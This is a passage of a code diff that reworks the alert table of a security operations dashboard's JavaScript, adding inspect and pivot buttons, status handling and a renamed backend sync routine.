+            if (tpBar) tpBar.style.width = tpPct + '%';
+            if (fpBar) fpBar.style.width = fpPct + '%';
+            if (tpPctEl) tpPctEl.textContent = tpPct + '% of classified';
+            if (fpPctEl) fpPctEl.textContent = fpPct + '% of classified';
+
+            if (typeof window.__socUpdateDiscoverLogs === 'function') {
+                window.__socUpdateDiscoverLogs(data.logs || []);
+            }
 
             const tbody = document.querySelector('#full-alerts-table tbody');
             if (tbody) {
                 tbody.innerHTML = '';
-                alerts.forEach(alert => {
-                    const isOpen = alert.status === 'OPEN';
-                    const sev = alert.severity || 'Medium';
-                    const sevClass = (sev === 'CRITICAL' || sev === 'HIGH' || sev === 'High') ? 'badge-danger' : 'badge-warning';
-                    const tr = document.createElement('tr');
-                    tr.dataset.searchable = '';
-                    tr.innerHTML =
-                        '<td class="table-primary mono">' + esc(alert.alert_uid) + '</td>' +
-                        '<td><strong>' + esc(alert.title) + '</strong> <small style="color:#9ca3af;">(' + esc(alert.mitre_tactic || 'AI') + ' · ' + esc(alert.ai_confidence) + '%)</small></td>' +
-                        '<td class="mono">' + esc(alert.source_ip || '-') + '</td>' +
-                        '<td class="mono">' + esc(alert.host || '-') + '</td>' +
-                        '<td><span class="badge ' + sevClass + '">' + esc(sev) + '</span></td>' +
-                        '<td><span class="badge ' + (isOpen ? 'badge-warning' : 'badge-success') + '">' + esc(alert.status) + '</span></td>' +
-                        '<td class="mono">' + esc(alert.created_at) + '</td>' +
-                        '<td><button type="button" class="classif-btn tp-btn ' + (!isOpen ? 'active' : '') + '" data-soc-tp="' + esc(alert.alert_uid) + '">TP</button> <button type="button" class="classif-btn fp-btn" data-soc-fp="' + esc(alert.alert_uid) + '">FP</button></td>' +
-                        '<td>' + (isOpen ? '<button type="button" class="table-action" data-soc-resolve="' + esc(alert.alert_uid) + '">Mark resolved</button>' : '✓ Resolved') + '</td>';
-                    tbody.appendChild(tr);
-                });
+                if (alerts.length === 0) {
+                    tbody.innerHTML = '<tr><td colspan="9" style="text-align:center;color:var(--text-muted);padding:1.5rem;">No active security alerts.</td></tr>';
+                } else {
+                    alerts.forEach(alert => {
+                        const isOpen = alert.status === 'OPEN' || alert.status === 'INVESTIGATING';
+                        const isFp = alert.status === 'FALSE_POSITIVE';
+                        const sev = alert.severity || 'MEDIUM';
+                        const sevClass = siem().severityBadgeClass ? siem().severityBadgeClass(sev) : 'badge-warning';
+                        const stClass = siem().statusBadgeClass ? siem().statusBadgeClass(alert.status) : 'badge-neutral';
+                        const ipHtml = siem().pivotButtonHtml ? siem().pivotButtonHtml('ip', alert.source_ip || '-') : esc(alert.source_ip || '-');
+                        const hostHtml = siem().pivotButtonHtml ? siem().pivotButtonHtml('host', alert.host || '-') : esc(alert.host || '-');
 
-                tbody.querySelectorAll('[data-soc-tp], [data-soc-resolve]').forEach(btn => {
-                    btn.addEventListener('click', async function() {
-                        const uid = btn.dataset.socTp || btn.dataset.socResolve;
-                        await fetch('api/alert_action.php', {
-                            method: 'POST',
-                            headers: { 'Content-Type': 'application/json' },
-                            body: JSON.stringify({ action: 'UPDATE_ALERT_STATUS', alert_uid: uid, status: 'CONFIRMED' })
-                        });
-                        syncSocWithMySQL();
-                    });
-                });
+                        const tr = document.createElement('tr');
+                        tr.className = 'is-clickable';
+                        tr.dataset.searchable = '';
+                        tr.innerHTML =
+                            '<td class="table-primary mono">' + esc(alert.alert_uid) + '</td>' +
+                            '<td><strong>' + esc(alert.title) + '</strong> <small style="color:var(--text-muted);">(' + esc(alert.mitre_tactic || 'SOAR') + ' · ' + esc(alert.ai_confidence) + '%)</small></td>' +
+                            '<td class="mono">' + ipHtml + '</td>' +
+                            '<td class="mono">' + hostHtml + '</td>' +
+                            '<td><span class="badge ' + sevClass + '">' + esc(sev) + '</span></td>' +
+                            '<td><span class="badge ' + stClass + '">' + esc(alert.status) + '</span></td>' +
+                            '<td class="mono">' + esc(alert.last_seen || alert.created_at) + '</td>' +
+                            '<td><button type="button" class="classif-btn tp-btn ' + (alert.status === 'CONFIRMED' ? 'active' : '') + '" data-soc-tp="' + esc(alert.alert_uid) + '">TP</button> <button type="button" class="classif-btn fp-btn ' + (isFp ? 'active' : '') + '" data-soc-fp="' + esc(alert.alert_uid) + '">FP</button></td>' +
+                            '<td><div style="display:flex;gap:6px;align-items:center;">' + (isOpen ? '<button type="button" class="table-action" data-soc-resolve="' + esc(alert.alert_uid) + '">Resolve</button>' : '<span style="color:var(--text-muted);font-size:11px;">Closed</span>') + '<button type="button" class="table-action" data-soc-inspect="' + esc(alert.alert_uid) + '">Inspect</button></div></td>';
 
-                tbody.querySelectorAll('[data-soc-fp]').forEach(btn => {
-                    btn.addEventListener('click', async function() {
-                        const uid = btn.dataset.socFp;
-                        await fetch('api/alert_action.php', {
-                            method: 'POST',
-                            headers: { 'Content-Type': 'application/json' },
-                            body: JSON.stringify({ action: 'UPDATE_ALERT_STATUS', alert_uid: uid, status: 'FALSE_POSITIVE' })
+                        tr.addEventListener('click', function(e) {
+                            if (e.target.closest('button')) return;
+                            if (siem().openInspector) siem().openInspector('alert', alert);
                         });
-                        syncSocWithMySQL();
+                        const inspBtn = tr.querySelector('[data-soc-inspect]');
+                        if (inspBtn) inspBtn.addEventListener('click', function() {
+                            if (siem().openInspector) siem().openInspector('alert', alert);
+                        });
+                        tbody.appendChild(tr);
                     });
-                });
+
+                    tbody.querySelectorAll('[data-soc-tp]').forEach(btn => {
+                        btn.addEventListener('click', () => sendAlertStatus(btn.dataset.socTp, 'CONFIRMED', 'Alert ' + btn.dataset.socTp + ' confirmed as True Positive.'));
+                    });
+                    tbody.querySelectorAll('[data-soc-resolve]').forEach(btn => {
+                        btn.addEventListener('click', () => sendAlertStatus(btn.dataset.socResolve, 'RESOLVED', 'Alert ' + btn.dataset.socResolve + ' marked as resolved.'));
+                    });
+                    tbody.querySelectorAll('[data-soc-fp]').forEach(btn => {
+                        btn.addEventListener('click', () => sendAlertStatus(btn.dataset.socFp, 'FALSE_POSITIVE', 'Alert ' + btn.dataset.socFp + ' marked as False Positive.'));
+                    });
+                }
+                if (typeof window.__socRefreshAlertTable === 'function') window.__socRefreshAlertTable();
             }
-        } catch (e) { console.error('SOC MySQL sync error:', e); }
+
+            renderInvestigateList(data);
+            renderRespondControls(data);
+            renderIncidentReports(data.incident_reports || []);
+        } catch (e) { console.error('SOC backend sync error:', e); }
     }
 
     const refreshBtn = document.getElementById('soc-refresh');
     if (refreshBtn) {
         refreshBtn.addEventListener('click', async function() {
-            await syncSocWithMySQL();
+            await syncSocWithBackend();
+            if (siem().showToast) siem().showToast('SOC telemetry refreshed.');
         });
     }
 
-    syncSocWithMySQL();
-    setInterval(syncSocWithMySQL, 3000);
+    window.__siemRefreshPage = syncSocWithBackend;
+    syncSocWithBackend();
+    setInterval(syncSocWithBackend, 3000);
 })();
 </script>
 </body>
